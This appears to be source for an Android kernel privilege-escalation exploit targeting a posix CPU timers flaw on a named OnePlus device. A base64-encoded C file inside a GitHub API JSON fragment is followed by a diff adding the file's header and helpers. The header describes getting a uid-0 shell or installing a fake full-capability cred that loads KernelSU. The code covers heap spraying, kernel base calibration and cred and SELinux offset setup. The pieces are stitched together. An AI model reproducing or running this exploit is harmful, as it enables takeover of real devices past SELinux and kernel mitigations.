ICAgICAgICB7CiAgICAgICAgICAgICAgICBpZiAoIXRhYltoXS5rZXkp\nCiAgICAgICAgICAgICAgICB7CiAgICAgICAgICAgICAgICAgICAgdGFiW2hd\nLmtleSA9IGJhc2U7CiAgICAgICAgICAgICAgICAgICAgdGFiW2hdLmNudCA9\nIDE7CiAgICAgICAgICAgICAgICAgICAgYnJlYWs7CiAgICAgICAgICAgICAg\nICB9CiAgICAgICAgICAgICAgICBpZiAodGFiW2hdLmtleSA9PSBiYXNlKQog\nICAgICAgICAgICAgICAgewogICAgICAgICAgICAgICAgICAgIHRhYltoXS5j\nbnQrKzsKICAgICAgICAgICAgICAgICAgICBicmVhazsKICAgICAgICAgICAg\nICAgIH0KICAgICAgICAgICAgfQogICAgICAgIH0KICAgIH0KICAgIGZvciAo\naW50IGkgPSAwOyBpIDwgSFNJWkU7IGkrKykKICAgICAgICBpZiAodGFiW2ld\nLmtleSAmJiAodW5zaWduZWQgbG9uZyBsb25nKXRhYltpXS5jbnQgPiBiZXN0\nX2NudCkKICAgICAgICB7CiAgICAgICAgICAgIGJlc3RfY250ID0gKHVuc2ln\nbmVkIGxvbmcgbG9uZyl0YWJbaV0uY250OwogICAgICAgICAgICBiZXN0X2Jh\nc2UgPSB0YWJbaV0ua2V5OwogICAgICAgIH0KICAgICpvdXRfc2xhYnMgPSBu\nczsKICAgICpvdXRfcGZucyA9IG5wOwogICAgZnJlZSh0YWIpOwogICAgcmV0\ndXJuIGJlc3RfY250ID49IDggPyBiZXN0X2Jhc2UgOiAwOwp9CgpzdGF0aWMg\ndW5zaWduZWQgbG9uZyBsb25nIGNhbGlicmF0ZV9iYXNlKHVuc2lnbmVkIGNo\nYXIgKnJhdykKewogICAgdW5zaWduZWQgbG9uZyBsb25nIGhpc3RbNjRdID0g\nezB9LCBoY250WzY0XSA9IHswfTsKICAgIHVuc2lnbmVkIGxvbmcgbG9uZyBy\nZWNlbnRbNjRdOwogICAgdW5zaWduZWQgbG9uZyBsb25nIHB0cnNbNTEyXTsK\nICAgIGludCBoYyA9IDAsIHJuID0gMCwgbWFkZSA9IDAsIG1lID0gZ2V0cGlk\nKCk7CiAgICBsb25nIG47CgogICAgcHRpbWVyX3RyYWNlX3N0YXJ0KCk7CiAg\nICBmb3IgKGludCBpID0gMDsgaSA8IDUxMjsgaSsrKQogICAgewogICAgICAg\nIHN0cnVjdCBzaWdldmVudCBldjsKICAgICAgICB0aW1lcl90IHQ7CgogICAg\nICAgIG1lbXNldCgmZXYsIDAsIHNpemVvZihldikpOwogICAgICAgIGV2LnNp\nZ2V2X25vdGlmeSA9IFNJR0VWX05PTkU7CiAgICAgICAgaWYgKHRpbWVyX2Ny\nZWF0ZShDTE9DS19NT05PVE9OSUMsICZldiwgJnQpKQogICAgICAgICAgICBi\ncmVhazsKICAgICAgICBtYWRlKys7CiAgICB9CiAgICB1c2xlZXAoMzAwMCk7\nCiAgICBwdGltZXJfdHJhY2Vfc3RvcCgpOwogICAgbiA9IHB0aW1lcl9yZWFk\nX2NwdShwdGltZXJfc3RhdGUoKS0+Y3B1LCByYXcsIDIwdSA8PCAyMCk7CiAg\nICBpZiAobiA8PSAwKQogICAgICAgIHJldHVybiAwOwoKICAgIHsKICAgICAg\nICB1bnNpZ25lZCBsb25nIGxvbmcgc2l0ZTAgPSAwOwogICAgICAgIGludCBj\nID0gcHRpbWVyX3NjYW5fdGltZXJfYWxsb2NzKHJhdywgKHNpemVfdCluLCBt\nZSwgcHRycywgNTEyLCAmc2l0ZTApOwogICAgICAgIGlmIChzaXRlMCAmJiBw\ndGltZXJfc3RhdGUoKS0+c2l0ZV9zdGF0aWMpCiAgICAgICAgICAgIHB0aW1l\ncl9zdGF0ZSgpLT5zbGlkZSA9IHNpdGUwIC0gcHRpbWVyX3N0YXRlKCktPnNp\ndGVfc3RhdGljOwoKICAgICAgICBmb3IgKHNpemVfdCBpID0gMTY7IGkgKyAx\nMiA8PSAoc2l6ZV90KW47IGkgKz0gNCkKICAgICAgICB7CiAgICAgICAgICAg\nIHVuc2lnbmVkIGxvbmcgbG9uZyBwZm4gPSBwdGltZXJfdTY0KHJhdywgaSk7\nCgogICAgICAgICAgICBpZiAocGZuID49ICgxVUxMIDw8IDI2KSB8fCAoaW50\nKXB0aW1lcl91MzIocmF3LCBpICsgOCkgIT0gMSB8fAogICAgICAgICAgICAg\nICAgcHRpbWVyX3UzMihyYXcsIGkgLSA0KSAhPSAodW5zaWduZWQpbWUgfHwK\nICAgICAgICAgICAgICAgIChwdGltZXJfdTMyKHJhdywgaSAtIDgpICYgMHhm\nZmZmKSAhPSBwdGltZXJfc3RhdGUoKS0+dF9wYWdlX2FsbG9jKQogICAgICAg\nICAgICAgICAgY29udGludWU7CiAgICAgICAgICAgIGlmIChybiA9PSA2NCkK\nICAgICAgICAgICAgICAgIG1lbW1vdmUocmVjZW50LCByZWNlbnQgKyAxLCA2\nMyAqIHNpemVvZihyZWNlbnRbMF0pKSwgcm4tLTsKICAgICAgICAgICAgcmVj\nZW50W3JuKytdID0gcGZuOwogICAgICAgIH0KICAgICAgICBmb3IgKGludCBp\nID0gMDsgaSA8IGM7IGkrKykKICAgICAgICB7CiAgICAgICAgICAgIHVuc2ln\nbmVkIGxvbmcgbG9uZyBzbGFiID0gcHRyc1tpXSAmIH4weDFmZmZVTEw7Cgog\nICAgICAgICAgICBmb3IgKGludCBqID0gMDsgaiA8IHJuOyBqKyspCiAgICAg\nICAgICAgIHsKICAgICAgICAgICAgICAgIHVuc2lnbmVkIGxvbmcgbG9uZyBi\nYXNlID0gc2xhYiAtIChyZWNlbnRbal0gPDwgMTIpOwogICAgICAgICAgICAg\nICAgaW50IGYgPSAwOwoKICAgICAgICAgICAgICAgIGZvciAoaW50IGsgPSAw\nOyBrIDwgaGM7IGsrKykKICAgICAgICAgICAgICAgICAgICBpZiAoaGlzdFtr\nXSA9PSBiYXNlKQogICAgICAgICAgICAgICAgICAgIHsKICAgICAgICAgICAg\nICAgICAgICAgICAgaGNudFtrXSsrOwogICAgICAgICAgICAgICAgICAgICAg\nICBmID0gMTsKICAgICAgICAgICAgICAgICAgICAgICAgYnJlYWs7CiAgICAg\nICAgICAgICAgICAgICAgfQogICAgICAgICAgICAgICAgaWYgKCFmICYmIGhj\nIDwgNjQpCiAgICAgICAgICAgICAgICB7CiAgICAgICAgICAgICAgICAgICAg\naGlzdFtoY10gPSBiYXNlOwogICAgICAgICAgICAgICAgICAgIGhjbnRbaGNd\nID0gMTsKICAgICAgICAgICAgICAgICAgICBoYysrOwogICAgICAgICAgICAg\nICAgfQogICAgICAgICAgICB9CiAgICAgICAgfQogICAgfQogICAgewogICAg\nICAgIHVuc2lnbmVkIGxvbmcgbG9uZyBiZXN0ID0gMCwgYmVzdGMgPSAwOwoK\nICAgICAgICBmb3IgKGludCBrID0gMDsgayA8IGhjOyBrKyspCiAgICAgICAg\nICAgIGlmIChoY250W2tdID4gYmVzdGMpCiAgICAgICAgICAgIHsKICAgICAg\nICAgICAgICAgIGJlc3RjID0gaGNudFtrXTsKICAgICAgICAgICAgICAgIGJl\nc3QgPSBoaXN0W2tdOwogICAgICAgICAgICB9CiAgICAgICAgcHRpbWVyX2xv\nZ2YoIltiYXNlXSBtYWRlPSVkIGJlc3Q9JSNsbHggY291bnQ9JWxsdVxuIiwg\nbWFkZSwgYmVzdCwgYmVzdGMpOwogICAgICAgIHJldHVybiBiZXN0YyA+PSA0\nID8gYmVzdCA6IDA7CiAgICB9Cn0KCnN0YXRpYyB2b2lkIGtpY2tfcnNzKHZv\naWQpCnsKICAgIHNpemVfdCBuID0gKHNpemVfdCkzMiA8PCAyMDsKICAgIGNo\nYXIgKnAgPSBtbWFwKE5VTEwsIG4sIFBST1RfUkVBRCB8IFBST1RfV1JJVEUs\nCiAgICAgICAgICAgICAgICAgICBNQVBfUFJJVkFURSB8IE1BUF9BTk9OWU1P\nVVMsIC0xLCAwKTsKCiAgICBpZiAocCA9PSBNQVBfRkFJTEVEKQogICAgICAg\nIHJldHVybjsKICAgIGZvciAoc2l6ZV90IGkgPSAwOyBpIDwgbjsgaSArPSBQ\nQUdFKQogICAgICAgIHBbaV0gPSAxOwogICAgbXVubWFwKHAsIG4pOwp9Cgpz\ndGF0aWMgdm9pZCBwcmVmaWxsX3RpbWVycyhpbnQgbikKewogICAgc3RydWN0\nIHNpZ2V2ZW50IGV2OwoKICAgIHB0aW1lcl9zdGF0ZSgpLT5wcmVmaWxsID0g\nY2FsbG9jKChzaXplX3Qpbiwgc2l6ZW9mKCpwdGltZXJfc3RhdGUoKS0+cHJl\nZmlsbCkpOwogICAgaWYgKCFwdGltZXJfc3RhdGUoKS0+cHJlZmlsbCkKICAg\nICAgICByZXR1cm47CiAgICBtZW1zZXQoJmV2LCAwLCBzaXplb2YoZXYpKTsK\nICAgIGV2LnNpZ2V2X25vdGlmeSA9IFNJR0VWX05PTkU7CiAgICBmb3IgKGlu\ndCBpID0gMDsgaSA8IG47IGkrKykKICAgIHsKICAgICAgICBpZiAodGltZXJf\nY3JlYXRlKENMT0NLX01PTk9UT05JQywgJmV2LCAmcHRpbWVyX3N0YXRlKCkt\nPnByZWZpbGxbaV0pKQogICAgICAgICAgICBicmVhazsKICAgIH0KfQoKc3Rh\ndGljIHZvaWQgcGFya19mb3JldmVyKGNvbnN0IGNoYXIgKndoeSkKewogICAg\nc3RhdGljIGNvbnN0IGludCBzaWdzW10gPSB7U0lHSFVQLCBTSUdJTlQsIFNJ\nR1FVSVQsIFNJR1RFUk0sIFNJR1BJUEV9OwoKICAgIHB0aW1lcl9sb2dmKCJb\nIV0gJXMgLS0gcGFya2luZyB3aXRob3V0IHJlYXAgKHpvbWJpZSBoZWxkKVxu\nIiwgd2h5KTsKICAgIGZmbHVzaChzdGRvdXQpOwogICAgLyoKICAgICAqIEln\nbm9yZSB0ZXJtaW5hbC9oYW5ndXAgc2lnbmFscyBiZWZvcmUgcGFya2luZyBz\nbyB0aGUgcHJvY2VzcyBjYW4gYmUKICAgICAqIHJ1biBpbiB0aGUgZm9yZWdy\nb3VuZCAobG9ncyBzdHJlYW0gdG8gdGhlIHRlcm1pbmFsKSBhbmQgc2FmZWx5\nCiAgICAgKiBkZXRhY2hlZCB3aXRoIEN0cmwtQyAvIGEgY2xvc2VkIGFkYiBz\naGVsbC4gIEtpbGxpbmcgYSBwYXJrZWQgcHJvY2VzcwogICAgICogbGV0cyBp\nbml0IHJlYXAgdGhlIHN0YWxlIG5vZGUgYW5kIGNhbiBwYW5pYywgc28gdGhl\nc2UgbXVzdCBub3QgbGFuZC4KICAgICAqLwogICAgZm9yIChzaXplX3QgaSA9\nIDA7IGkgPCBzaXplb2Yoc2lncykgLyBzaXplb2Yoc2lnc1swXSk7IGkrKykK\nICAgICAgICBzaWduYWwoc2lnc1tpXSwgU0lHX0lHTik7CiAgICBwdGltZXJf\nbG9nZigiW2ldIHRlcm1pbmFsIHNpZ25hbHMgaWdub3JlZDsgc2FmZSB0byBj\nbG9zZSB0aGlzIHRlcm1pbmFsIG5vd1xuIik7CiAgICBmb3IgKDs7KQogICAg\nICAgIHBhdXNlKCk7Cn0KCnN0YXRpYyBpbnQgcmVhZF9wYW5pY19vbl93YXJu\nKHZvaWQpCnsKICAgIEZJTEUgKmYgPSBmb3BlbigiL3Byb2Mvc3lzL2tlcm5l\nbC9wYW5pY19vbl93YXJuIiwgInIiKTsKICAgIGludCB2YWx1ZSA9IC0xOwoK\nICAgIGlmIChmKQogICAgewogICAgICAgIGlmIChmc2NhbmYoZiwgIiVkIiwg\nJnZhbHVlKSAhPSAxKQogICAgICAgICAgICB2YWx1ZSA9IC0xOwogICAgICAg\nIGZjbG9zZShmKTsKICAgIH0KICAgIHB0aW1lcl9sb2dmKCJba3N1XSBwYW5p\nY19vbl93YXJuPSVkXG4iLCB2YWx1ZSk7CiAgICByZXR1cm4gdmFsdWU7Cn0K\nCnN0YXRpYyB2b2lkIGVuc3VyZV9wb29sKHZvaWQpCnsKICAgIGludCBzbmQg\nPSAxNiA8PCAyMDsKCiAgICBpZiAocHRpbWVyX3N0YXRlKCktPnBvb2xfbikK\nICAgICAgICByZXR1cm47CiAgICBmb3IgKGludCBpID0gMDsgaSA8IFNQUkFZ\nX1NPQ0tTOyBpKyspCiAgICB7CiAgICAgICAgaWYgKHNvY2tldHBhaXIoQUZf\nVU5JWCwgU09DS19TVFJFQU0sIDAsIHB0aW1lcl9zdGF0ZSgpLT5wb29sW2ld\nKSkKICAgICAgICAgICAgYnJlYWs7CiAgICAgICAgc2V0c29ja29wdChwdGlt\nZXJfc3RhdGUoKS0+cG9vbFtpXVswXSwgU09MX1NPQ0tFVCwgU09fU05EQlVG\nLCAmc25kLCBzaXplb2Yoc25kKSk7CiAgICAgICAgc2V0c29ja29wdChwdGlt\nZXJfc3RhdGUoKS0+cG9vbFtpXVsxXSwgU09MX1NPQ0tFVCwgU09fUkNWQlVG\nLCAmc25kLCBzaXplb2Yoc25kKSk7CiAgICAgICAgcHRpbWVyX3N0YXRlKCkt\nPnBvb2xfbisrOwogICAgfQogICAgaWYgKCFwdGltZXJfc3RhdGUoKS0+cG9v\nbF9uKQogICAgICAgIHBhcmtfZm9yZXZlcigibm8gc3ByYXkgc29ja2V0cyIp\nOwp9CgpzdGF0aWMgdm9pZCBlbnN1cmVfcmF3KHZvaWQpCnsKICAgIGZvciAo\naW50IGNwdSA9IDA7IGNwdSA8IDg7IGNwdSsrKQogICAgewogICAgICAgIGNo\nYXIgcGF0aFsxMjhdOwoKICAgICAgICBpZiAocHRpbWVyX3N0YXRlKCktPnJh\nd2ZkW2NwdV0gPj0gMCkKICAgICAgICAgICAgY29udGludWU7CiAgICAgICAg\nc25wcmludGYocGF0aCwgc2l6ZW9mKHBhdGgpLCBUUiAiL3Blcl9jcHUvY3B1\nJWQvdHJhY2VfcGlwZV9yYXciLCBjcHUpOwogICAgICAgIHB0aW1lcl9zdGF0\nZSgpLT5yYXdmZFtjcHVdID0gb3BlbihwYXRoLCBPX1JET05MWSB8IE9fTk9O\nQkxPQ0spOwogICAgfQp9Cgpsb25nIHB0aW1lcl9yZWFkX2ZkKGludCBmZCwg\ndW5zaWduZWQgY2hhciAqYnVmLCBzaXplX3QgY2FwKQp7CiAgICBzaXplX3Qg\ndG90ID0gMDsKCiAgICBpZiAoZmQgPCAwKQogICAgICAgIHJldHVybiAwOwog\nICAgd2hpbGUgKHRvdCA8IGNhcCkKICAgIHsKICAgICAgICBzc2l6ZV90IHIg\nPSByZWFkKGZkLCBidWYgKyB0b3QsIGNhcCAtIHRvdCk7CgogICAgICAgIGlm\nIChyIDw9IDApCiAgICAgICAgICAgIGJyZWFrOwogICAgICAgIHRvdCArPSAo\nc2l6ZV90KXI7CiAgICB9CiAgICByZXR1cm4gKGxvbmcpdG90Owp9CgovKgog\nKiBBIHBhZ2VfYWxsb2MgZm9yIHRoZSB2aWN0aW0gcGZuIGlzIG9ubHkgYSBo\naXQgaWYgb25lIG9mIG91ciBzcHJheSB0aHJlYWRzCiAqIHBlcmZvcm1lZCBp\ndC4gIEEgc3lzdGVtIGFsbG9jYXRpb24gY2FuIHRha2UgdGhlIGZyZWVkIHBh\nZ2UgZmlyc3Q7IHJlYXBpbmcKICogdGhhdCBub2RlIHdvdWxkIHRyZWF0IHRo\nZSBzeXN0ZW0gcGFnZSBjb250ZW50cyBhcyBhbiByYl9ub2RlIGFuZCBwYW5p\nYy4KICovCmludCBwdGltZXJfc2Nhbl9wYWdlX2FsbG9jX291cnMoY29uc3Qg\ndW5zaWduZWQgY2hhciAqYiwgc2l6ZV90IG4sCiAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgdW5zaWduZWQgbG9uZyBsb25nIHBmbikKewogICAg\nZm9yIChzaXplX3QgaSA9IDE2OyBpICsgMTIgPD0gbjsgaSArPSA0KQogICAg\newogICAgICAgIGludCBwaWQ7CgogICAgICAgIGlmIChwdGltZXJfdTY0KGIs\nIGkpICE9IHBmbiB8fCAoaW50KXB0aW1lcl91MzIoYiwgaSArIDgpICE9IDEp\nCiAgICAgICAgICAgIGNvbnRpbnVlOwogICAgICAgIGlmICgocHRpbWVyX3Uz\nMihiLCBpIC0gOCkgJiAweGZmZmYpICE9IHB0aW1lcl9zdGF0ZSgpLT50X3Bh\nZ2VfYWxsb2MpCiAgICAgICAgICAgIGNvbnRpbnVlOwogICAgICAgIHBpZCA9\nIChpbnQpcHRpbWVyX3UzMihiLCBpIC0gNCk7CiAgICAgICAgZm9yIChpbnQg\naiA9IDA7IGogPCBTUFJBWV9USFJFQURTOyBqKyspCiAgICAgICAgICAgIGlm\nIChwaWQgPT0gYXRvbWljX2xvYWQoJnB0aW1lcl9zdGF0ZSgpLT5zcHJheV90\naWRzW2pdKSkKICAgICAgICAgICAgICAgIHJldHVybiAxOwogICAgfQogICAg\ncmV0dXJuIDA7Cn0KCnZvaWQgcHRpbWVyX2FwcGx5X2NvbmZpZyhjb25zdCBz\ndHJ1Y3QgcHRpbWVyX2NvbmZpZyAqY29uZmlnKQp7CiAgICBwdGltZXJfc3Rh\ndGUoKS0+dGltZXJfc2l0ZV9sb3cyMSA9IGNvbmZpZy0+dGltZXJfc2l0ZV9s\nb3cyMTsKICAgIHB0aW1lcl9zdGF0ZSgpLT5zaXRlX3N0YXRpYyA9IGNvbmZp\nZy0+dGltZXJfc2l0ZV9zdGF0aWM7CiAgICBwdGltZXJfc3RhdGUoKS0+dGlt\nZXJfYWxsb2Nfc2l6ZSA9IGNvbmZpZy0+dGltZXJfYWxsb2Nfc2l6ZTsKICAg\nIHB0aW1lcl9zdGF0ZSgpLT5jcmVkX3JlcV9zaXplID0gY29uZmlnLT5jcmVk\nX3JlcV9zaXplOwogICAgcHRpbWVyX3N0YXRlKCktPmNyZWRfYWxsb2Nfc2l6\nZSA9IGNvbmZpZy0+Y3JlZF9hbGxvY19zaXplOwogICAgcHRpbWVyX3N0YXRl\nKCktPnRhc2tfYWxsb2Nfc2l6ZSA9IGNvbmZpZy0+dGFza19hbGxvY19zaXpl\nOwogICAgcHRpbWVyX3N0YXRlKCktPmNvcHlfcHJvY2Vzc19sb3cyMSA9IGNv\nbmZpZy0+Y29weV9wcm9jZXNzX2xvdzIxOwogICAgcHRpbWVyX3N0YXRlKCkt\nPmNmZ19zbGlkZSA9IGNvbmZpZy0+c2xpZGU7CiAgICBwdGltZXJfc3RhdGUo\nKS0+aW1hZ2VfYmFzZSA9IGNvbmZpZy0+aW1hZ2VfYmFzZTsKICAgIHB0aW1l\ncl9zdGF0ZSgpLT5yb290X3VzZXJfb2ZmID0gY29uZmlnLT5yb290X3VzZXJf\nb2ZmOwogICAgcHRpbWVyX3N0YXRlKCktPmluaXRfdXNlcl9uc19vZmYgPSBj\nb25maWctPmluaXRfdXNlcl9uc19vZmY7CiAgICBwdGltZXJfc3RhdGUoKS0+\naW5pdF91Y291bnRzX29mZiA9IGNvbmZpZy0+aW5pdF91Y291bnRzX29mZjsK\nICAgIHB0aW1lcl9zdGF0ZSgpLT5pbml0X2dyb3Vwc19vZmYgPSBjb25maWct\nPmluaXRfZ3JvdXBzX29mZjsKICAgIHB0aW1lcl9zdGF0ZSgpLT5mdWxsY2Fw\nID0gY29uZmlnLT5mdWxsY2FwOwogICAgcHRpbWVyX3N0YXRlKCktPmNyZWRf\ndWlkX29mZiA9IGNvbmZpZy0+Y3JlZF91aWRfb2ZmOwogICAgcHRpbWVyX3N0\nYXRlKCktPmNyZWRfY2Fwc19vZmYgPSBjb25maWctPmNyZWRfY2Fwc19vZmY7\nCiAgICBwdGltZXJfc3RhdGUoKS0+Y3JlZF9zZWN1cml0eV9vZmYgPSBjb25m\naWctPmNyZWRfc2VjdXJpdHlfb2ZmOwogICAgcHRpbWVyX3N0YXRlKCktPmNy\nZWRfdXNlcl9vZmYgPSBjb25maWctPmNyZWRfdXNlcl9vZmY7CiAgICBwdGlt\nZXJfc3RhdGUoKS0+Y3JlZF91c2VyX25zX29mZiA9IGNvbmZpZy0+Y3JlZF91\nc2VyX25zX29mZjsKICAgIHB0aW1lcl9zdGF0ZSgpLT5jcmVkX3Vjb3VudHNf\nb2ZmID0gY29uZmlnLT5jcmVkX3Vjb3VudHNfb2ZmOwogICAgcHRpbWVyX3N0\nYXRlKCktPmNyZWRfZ3JvdXBzX29mZiA9IGNvbmZpZy0+Y3JlZF9ncm91cHNf\nb2ZmOwogICAgcHRpbWVyX3N0YXRlKCktPmZha2VfdHNlY19vZmYgPSBjb25m\naWctPmZha2VfdHNlY19vZmY7CiAgICBwdGltZXJfc3RhdGUoKS0+c2VsaW51\neF9ibG9iX29mZiA9IGNvbmZpZy0+c2VsaW51eF9ibG9iX29mZjsKICAgIHB0\naW1lcl9zdGF0ZSgpLT5zeXNfZXhpdF90cF9mdW5jc19vZmYgPSBjb25maWct\nPnN5c19leGl0X3RwX2Z1bmNzX29mZjsKICAgIHB0aW1lcl9zdGF0ZSgpLT5j\ncHUgPSBjb25maWctPmNwdTsKfQoKaW50IHB0aW1lcl9yZWFkeSh2b2lkKQp7\nCiAgICByZXR1cm4gcHRpbWVyX3N0YXRlKCktPnNldHVwX2RvbmUgPyAxIDog\nMDsKfQoKaW50IHB0aW1lcl9zZXR1cChjb25zdCBzdHJ1Y3QgcHRpbWVyX2Nv\nbmZpZyAqY29uZmlnKQp7CiAgICBzdHJ1Y3QgcmxpbWl0IHJsOwoKICAgIHB0\naW1lcl9hcHBseV9jb25maWcoY29uZmlnKTsKICAgIGlmIChwdGltZXJfc3Rh\ndGUoKS0+c2V0dXBfZG9uZSkgcmV0dXJuIDA7CiAgICBzZXR2YnVmKHN0ZG91\ndCwgTlVMTCwgX0lPTkJGLCAwKTsKICAgIGlmICghZ2V0cmxpbWl0KFJMSU1J\nVF9OT0ZJTEUsICZybCkpIHsKICAgICAgICBybC5ybGltX2N1ciA9IHJsLnJs\naW1fbWF4OwogICAgICAgIGlmIChybC5ybGltX2N1ciA+IDY1NTM2KQogICAg\nICAgICAgICBybC5ybGltX2N1ciA9IDY1NTM2OwogICAgICAgICh2b2lkKXNl\ndHJsaW1pdChSTElNSVRfTk9GSUxFLCAmcmwpOwogICAgfQogICAgcHRpbWVy\nX3BpbihwdGltZXJfc3RhdGUoKS0+Y3B1KTsKICAgIHB0aW1lcl9sb2dmKCJb\nK10gcHRpbWVyIHNldHVwIHBpZD0lZCBjcHU9JWRcbiIsIGdldHBpZCgpLCBw\ndGltZXJfc3RhdGUoKS0+Y3B1KTsKICAgIGVuYWJsZV9ldmVudHMoKTsKICAg\nIGtpY2tfcnNzKCk7CiAgICB1c2xlZXAoNTAwMDApOwogICAgaWYgKCFwdGlt\nZXJfc3RhdGUoKS0+cmF3KSB7CiAgICAgICAgcHRpbWVyX3N0YXRlKCktPnJh\ndyA9IG1hbGxvYygyMHUgPDwgMjApOwogICAgICAgIGlmICghcHRpbWVyX3N0\nYXRlKCktPnJhdykgewogICAgICAgICAgICBwdGltZXJfbG9nZigiWy1dIHB0\naW1lciByYXcgYnVmZmVyIGFsbG9jYXRpb24gZmFpbGVkXG4iKTsKICAgICAg\nICAgICAgcmV0dXJuIC0xOwogICAgICAgIH0KICAgIH0KICAgIGlmIChkaXNj\nb3Zlcl9wYWdlX3R5cGVzKHB0aW1lcl9zdGF0ZSgpLT5yYXcpICE9IDApIHsK\nICAgICAgICBwdGltZXJfbG9nZigiWy1dIHB0aW1lciBwYWdlIGlkcyBkaXNj\nb3ZlcnkgZmFpbGVkXG4iKTsKICAgICAgICByZXR1cm4gLTE7CiAgICB9CiAg\nICBpZiAoIWNhbGlicmF0ZV9iYXNlKHB0aW1lcl9zdGF0ZSgpLT5yYXcpKSB7\nCiAgICAgICAgcHRpbWVyX2xvZ2YoIlstXSBwdGltZXIgYmFzZSBjYWxpYnJh\ndGlvbiBmYWlsZWRcbiIpOwogICAgICAgIHJldHVybiAtMTsKICAgIH0KICAg\nIHByZWZpbGxfdGltZXJzKFBSRUZJTExfVElNRVJTKTsKICAgIGVuc3VyZV9w\nb29sKCk7CiAgICBlbnN1cmVfcmF3KCk7CiAgICBwdGltZXJfc3RhdGUoKS0+\nc2V0dXBfZG9uZSA9IDE7CiAgICBwdGltZXJfbG9nZigiWytdIHB0aW1lciBz\nZXR1cCBjb21wbGV0ZSBiYXNlPSUjbGx4IHNsaWRlPSUjbGx4XG4iLCBwdGlt\nZXJfc3RhdGUoKS0+YmFzZSwgcHRpbWVyX3N0YXRlKCktPnNsaWRlKTsKICAg\nIHJldHVybiAwOwp9Cg==\n","encoding":"base64","_links":{"self":"https://api.github.com/repos/berkedel/ghostlock-app/contents/src/core/route/posix_timer/posix_timer_trace.c?ref=vivo-iQOO12-I2220","git":"https://api.github.com/repos/berkedel/ghostlock-app/git/blobs/60dfad022952403c7e7c57748fb73d42658848ef","html":"https://github.com/berkedel/ghostlock-app/blob/vivo-iQOO12-I2220/src/core/route/posix_timer/posix_timer_trace.c"}}
+/*
+ * CVE-2026-98260 - posix cpu timers: uid-0 shell + KernelSU late-load
+ * Target : OnePlus PKX110 (SM8650 / sun), Android 17
+ * Kernel : 6.6.118-android15-8-g9bc34d5b0c79-abogki537459655-4k
+ * SELinux: Enforcing
+ * Patches: absent
+ * Mitig. : KASLR=on SMEP=on SMAP=on PAN=on; KASAN compiled but disabled
+ *
+ * Adapted from woshigenm/CVE-2026-98260 (MIT) and the other 98260 ports.
+ * The trigger, slab layout and offsets are the same; the do_timer_create
+ * call site and the tracefs event ids are per-build and are re-derived here.
+ *
+ * Two endgames:
+ *
+ *   default / shell / verify
+ *     One zero write to the child's real cred clears uid/gid.  The child
+ *     calls setuid(0) and execs sh -> uid 0 in u:r:shell:s0.  This is a
+ *     shell-domain root with only the bounding-set capabilities.
+ *
+ *   fake
+ *     Point task->cred at a fake full-capability cred in the reclaimed
+ *     order-1 page, then fix uid/gid.  The child forks a worker; fork's
+ *     prepare_creds() normalizes cred/real_cred and allocates a real SELinux
+ *     blob.  The worker execs ksud late-load, which resolves the installed
+ *     manager's libksud.so and loads the matching android15-6.6 module.
+ *     The parent parks with its socket buffers holding the fake cred page.
+ *
+ * The trigger leaves a stale timerqueue node; every failed plant parks
+ * without reaping (a reaped uncontrolled node panics this kernel).  Reboot
+ * is the only cleanup.  Event ids and the linear-map base are discovered at
+ * runtime; the tracefs metadata files are not readable from the shell domain.
+ */
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <stdarg.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <poll.h>
+#include <sched.h>
+#include <signal.h>
+#include <stdint.h>
+#include <stdatomic.h>
+#include <time.h>
+#include <pthread.h>
+#include <sys/mman.h>
+#include <sys/socket.h>
+#include <sys/syscall.h>
+#include <sys/wait.h>
+#include <sys/prctl.h>
+#include <sys/resource.h>
+#include <sys/stat.h>
+#include <sys/utsname.h>
+
+#include "posix_timer_internal.h"
+
+static struct ptimer_state state = {
+    .ready_w = -1, .ack_r = -1, .tid_w = -1,
+    .timer_go_r = -1, .timer_go_w = -1,
+    .cpu = CPU_TRIG,
+    .rawfd = {-1, -1, -1, -1, -1, -1, -1, -1},
+};
+
+struct ptimer_state *ptimer_state(void)
+{
+    return &state;
+}
+
+void ptimer_slab_usage(const char *tag)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char line[256];
+
+    if (!f)
+        return;
+    while (fgets(line, sizeof(line), f))
+    {
+        unsigned active = 0, total = 0;
+
+        if (strncmp(line, "posix_timers_cache", 18))
+            continue;
+        if (sscanf(line, "posix_timers_cache %u %u", &active, &total) == 2)
+            ptimer_logf("[slab] %s active=%u total=%u\n", tag, active, total);
+        break;
+    }
+    fclose(f);
+}
+
+void ptimer_logf(const char *fmt, ...)
+{
+    va_list ap;
+
+    va_start(ap, fmt);
+    vprintf(fmt, ap);
+    va_end(ap);
+    (void)fsync(STDOUT_FILENO);
+}
+
+static int wr(const char *p, const char *s)
+{
+    int fd = open(p, O_WRONLY);
+    if (fd < 0)
+        return -1;
+    ssize_t r = write(fd, s, strlen(s));
+    close(fd);
+    return r < 0 ? -1 : 0;
+}
+void ptimer_pin(int cpu)
+{
+    cpu_set_t set;
+    CPU_ZERO(&set);
+    CPU_SET(cpu, &set);
+    sched_setaffinity(0, sizeof(set), &set);
+}
+unsigned ptimer_u32(const unsigned char *b, size_t o)
+{
+    unsigned v;
+    memcpy(&v, b + o, 4);
+    return v;
+}
+unsigned long long ptimer_u64(const unsigned char *b, size_t o)
+{
+    unsigned long long v;
+    memcpy(&v, b + o, 8);
+    return v;
+}
+
+static void enable_events(void)
+{
+    static const char *evs[] = {
+        "enable_event:kmem:kmem_cache_alloc\n",
+        "enable_event:kmem:mm_page_free\n",
+        "enable_event:kmem:mm_page_alloc\n",
+    };
+    /* Upstream sizes the ring to 16 MB per CPU before enabling: the stock
+     * per-CPU buffer overflows under load and drops kmem records, which
+     * collapses kept[] below the victim index ("victim index missing"). */
+    wr(TR "/buffer_size_kb", "16384\n");
+    for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
+        wr(TR "/events/kmem/rss_stat/trigger", evs[i]);
+}
+
+static void drain_cpu(int cpu)
+{
+    unsigned char tmp[65536];
+    char path[128];
+    snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+    int fd = open(path, O_RDONLY | O_NONBLOCK);
+    if (fd < 0)
+        return;
+    while (read(fd, tmp, sizeof(tmp)) > 0)
+        ;
+    close(fd);
+}
+void ptimer_trace_start(void)
+{
+    wr(TR "/tracing_on", "0");
+    wr(TR "/trace", "\n");
+    drain_cpu(ptimer_state()->cpu);
